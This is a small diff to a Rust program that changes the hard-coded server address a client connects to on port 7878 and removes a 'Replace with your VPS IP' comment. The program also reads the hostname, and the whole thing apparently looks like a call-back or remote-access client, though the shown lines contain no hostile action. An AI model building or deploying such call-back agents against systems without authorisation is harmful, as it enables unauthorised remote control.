@@ -14,7 +14,7 @@ use hostname::get;
 
 #[tokio::main]
 async fn main() -> Result<(), Box<dyn Error>> {
-    let addr = "172.17.0.2:7878"; // Replace with your VPS IP
+    let addr = "172.20.0.2:7878";
     println!("[!] Connecting to server at {}...", addr);
     let stream = TcpStream::connect(addr).await?;
     let (reader, mut writer) = stream.into_split();
